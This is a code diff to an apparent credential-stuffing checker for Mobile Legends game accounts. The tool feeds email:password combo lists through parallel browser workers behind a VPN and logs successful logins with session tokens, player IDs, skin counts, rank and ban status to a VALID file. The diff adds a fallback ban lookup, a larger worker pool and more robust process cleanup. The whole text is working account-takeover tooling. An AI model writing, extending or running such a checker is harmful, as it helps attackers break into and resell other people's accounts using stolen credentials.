@@ -177,7 +177,7 @@ def _acquire_instance_lock():
             fh.close()
         except Exception:
             pass
-        raise RuntimeError(f"Another browser.py instance is already active (PID {old_pid}). Stop it before starting a new one.")
+        raise RuntimeError(f"Another old_browser_vpn.py instance is already active (PID {old_pid}). Stop it before starting a new one.")
 
 def _release_instance_lock(fh):
     if not fh:
@@ -298,7 +298,14 @@ def _emergency_cleanup():
 
 atexit.register(_emergency_cleanup)
 
+_SIG_COUNT = 0
+
+
 def _signal_exit_handler(signum, _frame):
+    global _SIG_COUNT
+    _SIG_COUNT += 1
+    if _SIG_COUNT >= 2 and _SIG_COUNT < 4:
+        return  # Ignore duplicate termination signals while finally: releases leases/Chromium
     raise SystemExit(128 + signum)
 
 for _sig_name in ("SIGTERM", "SIGHUP", "SIGBREAK"):
@@ -358,6 +365,7 @@ except Exception:
 INFO_OK = False
 get_player_info = None
 get_full_upas_info = None
+_check_account_ban = None
 DeviceManager = None
 INFO_IMPORT_ERR = None
 
@@ -368,6 +376,11 @@ try:
     try:
         from info import get_full_upas_info as _gfui
         get_full_upas_info = _gfui
+    except ImportError:
+        pass
+    try:
+        from info import _check_account_ban as _cab
+        _check_account_ban = _cab
     except ImportError:
         pass
     INFO_OK = True
@@ -1180,6 +1193,47 @@ def _extract_ban_reason(info_res) -> str | None:
         )
         return f"{reason} ({dur})" if dur else reason
     return None
+
+
+async def _lookup_valid_info_async(dm, guid_int: int, sess: str, upas: str = "", wid: int = 0):
+    global _lookup_exec
+    if not (INFO_OK and guid_int and sess and dm):
+        return None
+    _res_info = None
+    loop = asyncio.get_running_loop()
+    try:
+        if _lookup_exec is None:
+            from concurrent.futures import ThreadPoolExecutor
+            _lookup_exec = ThreadPoolExecutor(max_workers=32, thread_name_prefix="mlbb_info")
+        _tlk = time.monotonic()
+        if get_full_upas_info is not None:
+            _res_info = await asyncio.wait_for(
+                loop.run_in_executor(_lookup_exec, get_full_upas_info, guid_int, sess, dm, upas),
+                timeout=28.0,
+            )
+        else:
+            _res_info = await asyncio.wait_for(
+                loop.run_in_executor(_lookup_exec, get_player_info, guid_int, sess, dm, 5),
+                timeout=28.0,
+            )
+        _PERF.record_stall('lookup', time.monotonic() - _tlk)
+    except Exception as ie:
+        _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Full info timeout/err GUID {guid_int}: {type(ie).__name__}{W}")
+        dbg(f"w{wid} lookup err ({guid_int}): {ie}")
+    if _res_info is None and _check_account_ban is not None:
+        try:
+            _b_dl = time.monotonic() + 5.0
+            _b_ok, _bi_fb, _ = await asyncio.wait_for(
+                loop.run_in_executor(_lookup_exec, _check_account_ban, guid_int, sess, dm, "and", _b_dl),
+                timeout=6.0,
+            )
+            if _b_ok:
+                return {"status": "success", "full_data": {"ban_seen": True, "ban_info": _bi_fb}}
+        except Exception:
+            pass
+    if _res_info is None:
+        _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Full info failed/empty for GUID {guid_int} ({upas.split(':',1)[0]}){W}")
+    return _res_info
 
 
 def print_hit(email, password, d, info=None):
@@ -4829,36 +4883,10 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
         return True
 
     async def _lookup_player_valid(dec_d: dict, upas: str = ""):
-        global _lookup_exec
         guid = dec_d.get('guid', '')
         sess = dec_d.get('session', '')
         guid_int = int(guid) if str(guid).isdigit() else 0
-        if not (INFO_OK and guid_int and sess and dm):
-            return None
-        try:
-            if _lookup_exec is None:
-                from concurrent.futures import ThreadPoolExecutor
-                _lookup_exec = ThreadPoolExecutor(max_workers=8, thread_name_prefix="mlbb_info")
-            loop = asyncio.get_running_loop()
-            _tlk = time.monotonic()
-            if get_full_upas_info is not None:
-                _res_info = await asyncio.wait_for(
-                    loop.run_in_executor(_lookup_exec, get_full_upas_info, guid_int, sess, dm, upas),
-                    timeout=24.0,
-                )
-            else:
-                _res_info = await asyncio.wait_for(
-                    loop.run_in_executor(_lookup_exec, get_player_info, guid_int, sess, dm, 5),
-                    timeout=24.0,
-                )
-            _PERF.record_stall('lookup', time.monotonic() - _tlk)
-            if _res_info is None:
-                _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Full info failed/empty for GUID {guid_int} ({upas.split(':',1)[0]}){W}")
-            return _res_info
-        except Exception as ie:
-            _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Full info timeout/err GUID {guid_int}: {type(ie).__name__}{W}")
-            dbg(f"w{wid} lookup err ({guid_int}): {ie}")
-            return None
+        return await _lookup_valid_info_async(dm, guid_int, sess, upas, wid=wid)
 
     async def handle_result(kind: str, res_data: dict, user: str, passw: str, dec_d: dict, info_res=None) -> str | None:
         iso_time = now()
@@ -4875,7 +4903,9 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             bi_i = info_res.get('data', {}).get('basic_info', {}) if info_res and info_res.get('status') == 'success' else {}
             gi_i = info_res.get('data', {}).get('game_info', {}) if info_res and info_res.get('status') == 'success' else {}
             gid_s = f"{bi_i.get('player_id')}({bi_i.get('server')})" if bi_i.get('player_id') and bi_i.get('player_id') != 'Unknown' else ''
-            extra_tag = f"|ID:{gid_s}|Skin:{bi_i.get('skin_count', 0)}|Rank:{gi_i.get('current_rank', 'Unknown')}" if gid_s else ""
+            extra_tag = f"|ID:{gid_s}|Skin:{bi_i.get('skin_count', 0)}|Rank:{gi_i.get('current_rank', 'Unknown')}" if gid_s else (
+                "|WARN:BanUnchecked" if (INFO_OK and guid and sess and info_res is None) else ""
+            )
             append_line(FILES['VALID'], f"{user}:{passw}|{sess}|{guid}|{name}|{iso_time}{extra_tag}")
             full_card = info_res.get('full_card') if isinstance(info_res, dict) else None
             if full_card:
@@ -6382,9 +6412,10 @@ async def async_main():
         if auto_workers else
         f"{NUM_CONTEXTS} ctx x {2 if TWO_TAB else 1} tab ({NUM_CONTEXTS * (2 if TWO_TAB else 1)} streams)"
     )
+    done_in_combo = len(combos) - len(queue)
     _print_box("CONFIGURATION", [
         f" {c(WHITE)}Platform:{W} {c(CYAN)}{_PLAT['tag']} ({_PLAT['arch']}){W}",
-        f" {c(WHITE)}Queue   :{W} {c(GREEN)}{len(queue):,} accounts{W} {c(GRAY)}(tot:{len(combos):,}, done:{len(done_accounts):,}){W}",
+        f" {c(WHITE)}Queue   :{W} {c(GREEN)}{len(queue):,} accounts{W} {c(GRAY)}(tot:{len(combos):,}, done:{done_in_combo:,}){W}",
         f" {c(WHITE)}Workers :{W} {c(CYAN)}{_w_cfg_str}{W}",
         f" {c(WHITE)}Network :{W} {c(GOLD)}{_mode_str}{W}",
         f" {c(WHITE)}Output  :{W} {c(GRAY)}{shortpath(OUTPUT_DIR)}/{W}",
@@ -6432,6 +6463,8 @@ async def async_main():
                 pass
 
     if not queue:
+        stats['total'] = len(combos)
+        stats['checked'] = done_in_combo
         stats['status'] = 'DONE'
         _flush_status_json()
         p_out(f"{c(GREEN)}[*] All accounts in the combo file have already been checked.{W}")
@@ -6980,6 +7013,7 @@ async def async_main():
             sys.stdout.flush()
         _br_close_to = 2.0 if interrupted else 5.0
         _pw_stop_to = 1.5 if interrupted else 3.0
+        _desc_pids = _proc_descendants(_driver_pid) if (os.name != 'nt' and _driver_pid) else []
         if browser_ref[0]:
             try:
                 await asyncio.wait_for(browser_ref[0].close(), timeout=_br_close_to)
@@ -6991,6 +7025,13 @@ async def async_main():
             except BaseException:
                 _kill_driver_tree()
             _pw_instance = None
+        if os.name != 'nt':
+            for _dp in _desc_pids:
+                try:
+                    os.kill(_dp, signal.SIGKILL)
+                except Exception:
+                    pass
+        _kill_driver_tree()
         _driver_pid = None
         if _lookup_exec is not None:
             try:
